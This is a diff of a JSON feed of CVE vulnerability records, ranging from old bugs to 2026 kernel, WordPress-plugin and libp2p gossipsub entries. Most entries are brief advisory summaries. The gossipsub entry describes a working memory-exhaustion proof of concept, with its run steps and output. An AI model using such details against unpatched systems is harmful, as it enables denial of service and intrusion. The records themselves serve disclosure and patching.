-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\nnetpoll: fix a use-after-free on shutdown path\n\nThere is a use-after-free error on netpoll, which is clearly detected by\nKASAN.\n\n      BUG: KASAN: slab-use-after-free in _raw_spin_lock_irqsave+0x3b/0x80\n      Read of size 1 at addr ... by task kworker/9:1\n      Workqueue: events queue_process\n      Call Trace:\n       skb_dequeue+0x1e/0xb0\n       queue_process+0x2c/0x600\n       process_scheduled_works+0x4b6/0x850\n       worker_thread+0x414/0x5a0\n      Allocated by task 242:\n       __netpoll_setup+0x201/0x4a0\n       netpoll_setup+0x249/0x550\n       enabled_store+0x32f/0x380\n      Freed by task 0:\n       kfree+0x1b7/0x540\n       rcu_core+0x3f8/0x7a0\n\nThe problem happens when there is a pending TX worker running in\nparallel with the cleanup path.\n\nThis is what happens on netpoll shutdown path:\n\n1) __netpoll_cleanup() is called\n2) set dev->npinfo to NULL\n3) call_rcu() with rcu_cleanup_netpoll_info()\n  3.1) rcu_cleanup_netpoll_info() tries to cancel all workers with\n       cancel_delayed_work(), but doesn't wait for the worker to finish\n4) and kfree(npinfo);\n\nBecause 3.1) doesn't really cancel the work, as the comment says \"we\ncan't call cancel_delayed_work_sync here, as we are in softirq\", the TX\nworker can run after 4).\n\nTl;DR: queue_process() is not an RCU reader, it reaches npinfo through\nthe work item via container_of().\n\nUse disable_delayed_work_sync() to ensure the worker is completely\nstopped and prevent any future re-arming attempts. Once npinfo is set\nto NULL, senders will bail out and not queue new work. The disable flag\nensures any in-flight re-arming attempts also fail silently.\n\nIn the future, we can do the cleanup inline here without needing the\nnpinfo->rcu rcu_head, but that is net-next material.",
-      "cvssScore": 7.8,
-      "severity": "High",
-      "published": "2026-07-25",
-      "modified": null,
-      "cwe": "CWE-416",
-      "references": [
-        "https://git.kernel.org/stable/c/45f1458a85017a023f138b22ac5c76abd477db42",
-        "https://git.kernel.org/stable/c/5ed09a108d93a3b002cc79823d9455b50c4a8be7",
-        "https://git.kernel.org/stable/c/95ecc5b58042f6b6743b589e6588f1cd7ba336aa",
-        "https://git.kernel.org/stable/c/a33f37f8d079da7236ed7b7e2aed2a34ab81e7cf",
-        "https://git.kernel.org/stable/c/b67625b85c4b1a3725f4be9c6dd8ce3399d11732"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-63805",
-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: nx - fix nx_crypto_ctx_exit argument\n\nnx_crypto_ctx_shash_exit calls nx_crypto_ctx_exit with crypto_shash_ctx(...)\nbut crypto_shash_ctx gives a nx_crypto_ctx *, not a crypto_tfm *.\n\nFix the type in nx_crypto_ctx_exit and drop the bogus crypto_tfm_ctx\ncall.\n\nThis fixes the following oops:\n\n  BUG: Unable to handle kernel data access at 0xc0403effffffffc8\n  Faulting instruction address: 0xc000000000396cb4\n  Oops: Kernel access of bad area, sig: 11 [#15]\n  Call Trace:\n   nx_crypto_ctx_shash_exit+0x24/0x60\n   crypto_shash_exit_tfm+0x28/0x40\n   crypto_destroy_tfm+0x98/0x140\n   crypto_exit_ahash_using_shash+0x20/0x40\n   crypto_destroy_tfm+0x98/0x140\n   hash_release+0x1c/0x30\n   alg_sock_destruct+0x38/0x60\n   __sk_destruct+0x48/0x2b0\n   af_alg_release+0x58/0xb0\n   __sock_release+0x68/0x150\n   sock_close+0x20/0x40\n   __fput+0x110/0x3a0\n   sys_close+0x48/0xa0\n   system_call_exception+0x140/0x2d0\n   system_call_common+0xf4/0x258\n\n.. which came from hardlink(1) opportunistically using AF_ALG.\n\nThe same problem exists with nx_crypto_ctx_skcipher_exit getting a context\nit wasn't expecting, but apparently nobody hit that for years.",
-      "cvssScore": 7.8,
-      "severity": "High",
-      "published": "2026-07-19",
+      "published": "2000-07-21",
       "modified": null,
       "cwe": null,
       "references": [
-        "https://git.kernel.org/stable/c/256bcb6bb0fb0fce128a069b414bf78a3b239e4c",
-        "https://git.kernel.org/stable/c/4e67f504ee9ded15e256b64f4fde150e917381d7",
-        "https://git.kernel.org/stable/c/833033e6e55acf11304ff7bbbdf18351d139c281",
-        "https://git.kernel.org/stable/c/8d8507a457667f23477a15496b91908a5b5b7cf3"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0295.html",
+        "http://www.securityfocus.com/bid/1506",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0295.html",
+        "http://www.securityfocus.com/bid/1506"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-114175",
-      "summary": "Missing Authorization vulnerability in DigitalME eRoom eroom-zoom-meetings-webinar allows Exploiting Incorrectly Configured Access Control Security Levels.This issue affects eRoom: from n/a through 1.7.1.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-114175",
-        "https://patchstack.com/database/wordpress/plugin/eroom-zoom-meetings-webinar/vulnerability/wordpress-eroom-plugin-1-7-1-settings-change-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-112242",
-      "summary": "Incorrect Privilege Assignment vulnerability in Cozmoslabs Profile Builder profile-builder allows Privilege Escalation.This issue affects Profile Builder: from n/a through 4.0.4.",
-      "cvssScore": 8.8,
+      "id": "CVE-2001-0622",
+      "summary": "The web management service on Cisco Content Service series 11000 switches (CSS) before WebNS 4.01B29s or WebNS 4.10B17s allows a remote attacker to gain additional privileges by directly requesting the web management URL instead of navigating through the interface.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2026-10-22",
-      "modified": null,
-      "cwe": "CWE-266",
-      "references": [
-        "https://patchstack.com/database/wordpress/plugin/profile-builder/vulnerability/wordpress-profile-builder-plugin-4-0-4-privilege-escalation-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-112843",
-      "summary": "Missing Authorization vulnerability in WP Chill Strong Testimonials strong-testimonials allows Exploiting Incorrectly Configured Access Control Security Levels.This issue affects Strong Testimonials: from n/a through 3.3.14.",
-      "cvssScore": 4.2,
-      "severity": "Medium",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-112843",
-        "https://patchstack.com/database/wordpress/plugin/strong-testimonials/vulnerability/wordpress-strong-testimonials-plugin-3-3-14-broken-access-control-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2025-66533",
-      "summary": "Improper Control of Generation of Code ('Code Injection') vulnerability in StellarWP GiveWP give allows Code Injection.This issue affects GiveWP: from n/a through <= 4.13.1.",
-      "cvssScore": 6.1,
-      "severity": "Medium",
-      "published": "2025-12-09",
-      "modified": "2026-10-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2025-66533",
-        "https://patchstack.com/database/Wordpress/Plugin/give/vulnerability/wordpress-givewp-plugin-4-13-1-arbitrary-shortocde-execution-vulnerability?_s_id=cve",
-        "https://vdp.patchstack.com/database/Wordpress/Plugin/give/vulnerability/wordpress-givewp-plugin-4-13-1-arbitrary-shortocde-execution-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-96596",
-      "summary": "Loop with Unreachable Exit Condition ('Infinite Loop') vulnerability in Erlang OTP stdlib (erl_tar module), hexpm hex_core (hex_erl_tar module), hexpm hex (mix_hex_erl_tar module) and erlang rebar3 (r3_hex_erl_tar module) allows an attacker who supplies a tar archive to cause a denial of service via a crafted GNU sparse member.\n\nWhen erl_tar:extract/1,2 writes a member to disk, erl_tar:stream_to_file_loop/3 reads it in chunks of 65536 bytes by default. For a GNU sparse member whose sparse map ends before its real size, erl_tar:do_sparse_read/3 matches its trailing-hole clause before its zero-length clause. After the chunk is used up, the trailing-hole clause reads zero bytes, does not advance the position, and recurses forever. A 2048-byte archive keeps the extracting process and one scheduler busy until the process is killed. The {max_size, N} option prevents this only when N is below the real size of the member. Extraction with the memory option is not affected.\n\nhex_core ships its own copy of erl_tar as hex_erl_tar, and Hex and rebar3 ship hex_core with prefixed module names (mix_hex_erl_tar and r3_hex_erl_tar). These copies contain the same code and do not call stdlib's erl_tar, so they are affected on any OTP version. OTP 28 is not affected, but an application running on OTP 28 is affected if it extracts archives through an affected version of hex_core, Hex or rebar3.\n\nThis issue affects OTP from OTP 29.0 before OTP 29.1.2, corresponding to rebar3 from 3.27.1 before 3.28.0, and stdlib from 8.0 before 8.1.1, and hex from 2.4.2 before 2.5.3; hex_core: from 0.14.0 before 0.20.1.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-10-14",
-      "modified": null,
-      "cwe": "CWE-835",
-      "references": [
-        "https://cna.erlef.org/cves/CVE-2026-96596.html",
-        "https://github.com/erlang/otp/commit/3086307f311b78b38644a7787a3aca6a3f95a9d5",
-        "https://github.com/erlang/otp/commit/fbf2c7194f6fce4b7b66dc0bcaa4f6b4b85e088f",
-        "https://github.com/erlang/otp/security/advisories/GHSA-phm5-m6cj-5382",
-        "https://github.com/erlang/rebar3/commit/23dbdb5d1f87f56902aef296c88a20049cd0c6e4"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0644",
-      "summary": "Kdbg 1.1.0 through 1.2.8 does not check permissions of the .kdbgrc file, which allows local users to execute arbitrary commands.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-09-07",
+      "published": "2001-08-14",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://lists.debian.org/debian-devel-changes/2003/09/msg00767.html",
-        "http://lists.kde.org/?l=kde-announce&m=106296509815092&w=2",
-        "http://www.redhat.com/support/errata/RHSA-2005-416.html",
-        "http://lists.debian.org/debian-devel-changes/2003/09/msg00767.html",
-        "http://lists.kde.org/?l=kde-announce&m=106296509815092&w=2"
+        "http://www.cisco.com/warp/public/707/arrowpoint-webmgmt-vuln-pub.shtml",
+        "http://www.osvdb.org/1848",
+        "http://www.securityfocus.com/bid/2806",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6631",
+        "http://www.cisco.com/warp/public/707/arrowpoint-webmgmt-vuln-pub.shtml"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0301",
-      "summary": "Buffer overflow in Analog before 4.16 allows remote attackers to execute arbitrary commands by using the ALIAS command to construct large strings.",
+      "id": "CVE-2001-0628",
+      "summary": "Microsoft Word 2000 does not check AutoRecovery (.asd) files for macros, which allows a local attacker to execute arbitrary macros with the user ID of the Word user.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-08-14",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://support.microsoft.com/support/kb/articles/Q274/2/28.asp",
+        "http://www.securityfocus.com/bid/2760",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6614",
+        "http://support.microsoft.com/support/kb/articles/Q274/2/28.asp",
+        "http://www.securityfocus.com/bid/2760"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0629",
+      "summary": "HP Event Correlation Service (ecsd) as included with OpenView Network Node  Manager 6.1 allows a remote attacker to gain addition privileges via a buffer overflow attack in the '-restore_config' command line parameter.",
       "cvssScore": 10,
       "severity": "Critical",
-      "published": "2001-05-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0264.html",
-        "http://archives.neohapsis.com/archives/linux/redhat/2001-q1/0056.html",
-        "http://www.analog.cx/security2.html",
-        "http://www.debian.org/security/2001/dsa-033",
-        "http://www.osvdb.org/1762"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0312",
-      "summary": "Linksys WAP55AG 1.07 allows remote attackers with access to an SNMP read only community string to gain access to read/write communtiy strings via a query for OID 1.3.6.1.4.1.3955.2.1.13.1.2.",
-      "cvssScore": 6.4,
-      "severity": "Medium",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107712101324233&w=2",
-        "http://marc.info/?l=bugtraq&m=107730681012131&w=2",
-        "http://www.securityfocus.com/bid/9688",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15257",
-        "http://marc.info/?l=bugtraq&m=107712101324233&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0313",
-      "summary": "Buffer overflow in PSOProxy 0.91 allows remote attackers to cause a denial of service and possibly execute arbitrary code via a long HTTP request, as demonstrated using a long (1) GET argument or (2) method name.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107730731900261&w=2",
-        "http://www.securityfocus.com/bid/9706",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15275",
-        "http://marc.info/?l=bugtraq&m=107730731900261&w=2",
-        "http://www.securityfocus.com/bid/9706"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1139",
-      "summary": "The installation of Microsoft Exchange 2000 before Rev. A creates a user account with a known password, which could allow attackers to gain privileges, aka the \"Exchange User Account\" vulnerability.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": "CWE-798",
-      "references": [
-        "http://www.securityfocus.com/bid/1958",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-088",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5537",
-        "http://www.securityfocus.com/bid/1958",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-088"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1140",
-      "summary": "Recourse ManTrap 1.6 does not properly hide processes from attackers, which could allow attackers to determine that they are in a honeypot system by comparing the results from kill commands with the process listing in the /proc filesystem.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0041.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0100.html",
-        "http://www.securityfocus.com/bid/1908",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5473",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0041.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1141",
-      "summary": "Recourse ManTrap 1.6 modifies the kernel so that \"..\" does not appear in the /proc listing, which allows attackers to determine that they are in a honeypot system.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0041.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0100.html",
-        "http://marc.info/?l=bugtraq&m=97349791405580&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5473",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-11/0041.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-119793",
-      "summary": "### Summary\nA single gossipsub peer can grow a node's `topics` map without bound by flooding subscription RPCs, because the default configuration has no global, per-peer, or topic-length cap and peer scoring does not penalise subscription volume. The peer is never greylisted, so the growth continues toward OOM.\n\n### Details\n`handleReceivedSubscription` (`packages/gossipsub/src/gossipsub.ts:1028`, line 1036) runs `this.topics.set(topic, new Set())` for every distinct topic string:\n\n```ts\nprivate handleReceivedSubscription (from, topic, subscribe) {\n  let topicSet = this.topics.get(topic)\n  if (subscribe) {\n    if (topicSet == null) {\n      topicSet = new Set()\n      this.topics.set(topic, topicSet)   // no global cap, no per-peer cap\n    }\n    topicSet.add(from.toString())\n  }\n}\n```\n\nThe only topical gate (`gossipsub.ts:981`, `if (this.allowedTopics != null && !this.allowedTopics.has(topic)) return`) is skipped when `allowedTopics` is null — the default. Subscriptions are unsigned RPC metadata (no signature needed); `decodeRpc`'s per-RPC limit caps count (`maxSubscriptions = 5000`) but not topic-string length or aggregate size; and the peer-scoring components P1–P7 have no subscription-volume term, so the attacker's score stays at 0 (above the `graylistThreshold` of −80) and `acceptFrom` keeps returning true. Verified on js-libp2p commit `a04f5e0`, where `@libp2p/gossipsub` reads `16.0.4`.\n\n### PoC\nFull PoC attached (`gossipsub-topics-unbounded-growth-poc.tar.gz`). Build the js-libp2p monorepo at the affected version (`npm install --ignore-scripts && npm run build`), extract the package inside the monorepo root (sibling of `packages/`), then `cd gossipsub-topics-unbounded-growth-poc && node attack.mjs`. Expected (default config):\n\n```\n[*] sending 300 RPC frames x 4000 unique ~190-byte topic subscriptions (1,200,000 topics total)\n[*]   progress: 88% sent | victim topics=1,032,000 rss=740MB peers=1\n[*] victim quiesced: topics=~1,100,000 rss=~870MB peers=1\n[!] Vulnerability reproduced: one connected peer grew the victim's gossipsub topics map to ~1.1M entries (RSS +~900MB) with 300 subscription RPCs — no global, per-peer, or topic-length cap in the default config\n```\n\nControl run (`ALLOWED_TOPICS=legit-topic`, i.e. `node attack.mjs control`): the identical flood is rejected at the `allowedTopics` gate and the topics map stays at 0 entries — confirming the vulnerable condition is the default `allowedTopics`-unset config. The map grows monotonically with no cap until the victim's own resource pressure trips; on disconnect `removePeer` performs an O(N) sweep over every topic entry (a secondary CPU cost) while the ~1 GB heap stays committed.\n\n### Impact\nCWE-400/CWE-770. Every node running default gossipsub is affected; the attacker needs only one connection and is never rate-limited or greylisted. Growth continues toward OOM; on disconnect the O(N) `removePeer` sweep adds CPU cost. Suggested fix: bound by default (not opt-in) — a global cap on `topics.size`, a per-peer subscription cap with a P7 behaviour penalty so `acceptFrom` eventually greylists, a topic-string length cap at decode time, and/or flipping `allowedTopics` to deny-by-default; make `removePeer`'s topic iteration non-blocking/capped.\n\n[gossipsub-topics-unbounded-growth-poc.tar.gz](https://github.com/user-attachments/files/30452451/gossipsub-topics-unbounded-growth-poc.tar.gz)",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-11-17",
-      "modified": "2026-11-17",
-      "cwe": {
-        "cwe_id": "CWE-400",
-        "name": "Uncontrolled Resource Consumption"
-      },
-      "references": [
-        "https://github.com/libp2p/js-libp2p/security/advisories/GHSA-x2vm-cf3p-m2w8",
-        "https://github.com/libp2p/js-libp2p/pull/3593",
-        "https://github.com/libp2p/js-libp2p/commit/d5534174d8b7d23ac1bd45a7e738664fbfb0cf4c",
-        "https://github.com/libp2p/js-libp2p/releases/tag/gossipsub-v17.0.0",
-        "https://github.com/advisories/GHSA-x2vm-cf3p-m2w8"
-      ],
-      "vulnerableProducts": [
-        "@libp2p/gossipsub npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0494",
-      "summary": "Multiple extfs backend scripts for GNOME virtual file system (VFS) before 1.0.1 may allow remote attackers to perform certain unauthorized actions via a gnome-vfs URI.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-11-23",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://rpmfind.net/linux/RPM/suse/9.3/i386/suse/i586/gnome-vfs-1.0.5-816.2.i586.html",
-        "http://www.redhat.com/support/errata/RHSA-2004-373.html",
-        "https://bugzilla.fedora.us/show_bug.cgi?id=1944",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16897",
-        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A9854"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0333",
-      "summary": "tcpdump, Ethereal, and other sniffer packages allow remote attackers to cause a denial of service via malformed DNS packets in which a jump offset refers to itself, which causes tcpdump to enter an infinite loop while decompressing the packet.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-05-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/1165",
-        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.SOL.4.10.10005021942380.2077-100000%40paranoia.pgci.ca",
-        "http://www.securityfocus.com/bid/1165",
-        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.SOL.4.10.10005021942380.2077-100000%40paranoia.pgci.ca"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0772",
-      "summary": "Denial of service in Compaq Management Agents and the Compaq Survey Utility via a long string sent to port 2301.",
-      "cvssScore": 6.4,
-      "severity": "Medium",
-      "published": "1999-06-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0772",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0772"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0804",
-      "summary": "Denial of service in Linux 2.2.x kernels via malformed ICMP packets containing unusual types, codes, and IP header lengths.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1999-06-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/302",
-        "http://www.securityfocus.com/bid/302"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1063",
-      "summary": "CDomain whois_raw.cgi whois CGI script allows remote attackers to execute arbitrary commands via shell metacharacters in the fqdn parameter.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "1999-06-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/14019",
-        "http://www.securityfocus.com/bid/304",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/2251",
-        "http://www.securityfocus.com/archive/1/14019",
-        "http://www.securityfocus.com/bid/304"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0993",
-      "summary": "Unknown vulnerability in HP Instant Support Enterprise Edition (ISEE) product U2512A for HP-UX 11.00 and 11.11 may allow authenticated users to access restricted files.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-10-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/hp/2002-q3/0023.html",
-        "http://www.iss.net/security_center/static/9620.php",
-        "http://www.securityfocus.com/bid/5267",
-        "http://archives.neohapsis.com/archives/hp/2002-q3/0023.html",
-        "http://www.iss.net/security_center/static/9620.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2271",
-      "summary": "Buffer overflow in BigFun 1.51b IRC client, when the Direct Client Connection (DCC) option is used, allows remote attackers to cause a denial of service (crash) via a long string.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-12-31",
+      "published": "2001-08-14",
       "modified": null,
       "cwe": "CWE-119",
       "references": [
-        "http://www.securiteam.com/exploits/6G003156AE.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10757",
-        "http://www.securiteam.com/exploits/6G003156AE.html",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10757"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-05/0226.html",
+        "http://www.securityfocus.com/bid/2761",
+        "http://www1.itrc.hp.com/service/cki/docDisplay.do?docId=HPSBUX0107-158",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6582",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-05/0226.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2272",
-      "summary": "Tomcat 4.0 through 4.1.12, using mod_jk 1.2.1 module on Apache 1.3 through 1.3.27, allows remote attackers to cause a denial of service (desynchronized communications) via an HTTP GET request with a Transfer-Encoding chunked field with invalid values.",
-      "cvssScore": 7.8,
+      "id": "CVE-2000-0125",
+      "summary": "wwwthreads does not properly cleanse numeric data or table names that are passed to SQL queries, which allows remote attackers to gain privileges for wwwthreads forums.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": "CWE-119",
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0045.html",
-        "http://www.securityfocus.com/bid/6320",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10771",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0045.html",
-        "http://www.securityfocus.com/bid/6320"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1372",
-      "summary": "Triactive Remote Manager with Basic authentication enabled stores the username and password in cleartext in registry keys, which could allow local users to gain privileges.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "1999-02-19",
+      "published": "2000-02-03",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=91966339502073&w=2",
-        "http://marc.info/?l=bugtraq&m=91966339502073&w=2"
+        "http://www.securityfocus.com/bid/967",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.LNX.4.10.10002031027120.15921-100000%40eight.wiretrip.net",
+        "http://www.securityfocus.com/bid/967",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.LNX.4.10.10002031027120.15921-100000%40eight.wiretrip.net"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0512",
+      "summary": "Cisco IOS 12.2 and earlier generates a \"% Login invalid\" message instead of prompting for a password when an invalid username is provided, which allows remote attackers to identify valid usernames on the system and conduct brute force password guessing, as reported for the Aironet Bridge.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-08-27",
+      "modified": null,
+      "cwe": "CWE-310",
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0056.html",
+        "http://www.cisco.com/warp/public/707/cisco-sn-20030724-ios-enum.shtml",
+        "http://www.kb.cert.org/vuls/id/886796",
+        "http://www.vigilante.com/inetsecurity/advisories/VIGILANTE-2003002.htm",
+        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A5824"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0620",
+      "summary": "Cross-site scripting (XSS) vulnerability in (1) newreply.php or (2) newthread.php in vBulletin 3.0.1 allows remote attackers to inject arbitrary HTML or script as other users via the Edit-panel.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2004-12-06",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108809720026642&w=2",
+        "http://www.securityfocus.com/bid/10602",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16502",
+        "http://marc.info/?l=bugtraq&m=108809720026642&w=2",
+        "http://www.securityfocus.com/bid/10602"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-92566",
+      "summary": "DataGear through 6.0.0 contains a server-side request forgery vulnerability in the /dataSet/preview/Http endpoint that allows unauthenticated attackers to execute arbitrary HTTP requests by supplying a caller-controlled URI. Attackers can issue GET, POST, PUT, PATCH, or DELETE requests to internal endpoints and cloud metadata services, receiving full response bodies without authentication or validation.",
+      "cvssScore": 5.3,
+      "severity": "Medium",
+      "published": "2026-09-16",
+      "modified": "2026-09-16",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-92566",
+        "https://github.com/datageartech/datagear/issues/37",
+        "https://github.com/datageartech/datagear",
+        "https://github.com/datageartech/datagear/blob/fedefd4269b123e1e4f3e029906ed6e6f378c989/datagear-analysis/src/main/java/org/datagear/analysis/support/HttpDataSet.java#L386-L392",
+        "https://github.com/datageartech/datagear/blob/fedefd4269b123e1e4f3e029906ed6e6f378c989/datagear-web/src/main/java/org/datagear/web/config/CoreConfigSupport.java#L386-L390"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-89031",
+      "summary": "Adenion Blog2Social plugin for WordPress before 9.1.0 allows low-privileged users to modify the scheduled post records of other users. The b2s_calendar_move_post AJAX handler in includes/Ajax/Post.php issues an UPDATE against the b2s_posts table using only the attacker-supplied b2s_id primary key with no blog_user_id ownership constraint, allowing any user with the edit_posts capability to reschedule, suppress, or alter the publication state of any other user's scheduled social media post.",
+      "cvssScore": 5.3,
+      "severity": "Medium",
+      "published": "2026-09-16",
+      "modified": "2026-09-16",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-89031",
+        "https://wordpress.org/plugins/blog2social/#developers",
+        "https://www.vulncheck.com/advisories/blog2social-wordpress-plugin-broken-access-control-via-b2s-calendar-move-post"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0420",
+      "summary": "The Windows Shell application in Windows 98, Windows ME, Windows NT 4.0, Windows 2000, Windows XP, and Windows Server 2003 allows remote attackers to execute arbitrary code by spoofing the type of a file via a CLSID specifier in the filename, as demonstrated using Internet Explorer 6.0.2800.1106 on Windows XP.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2004-07-07",
+      "modified": null,
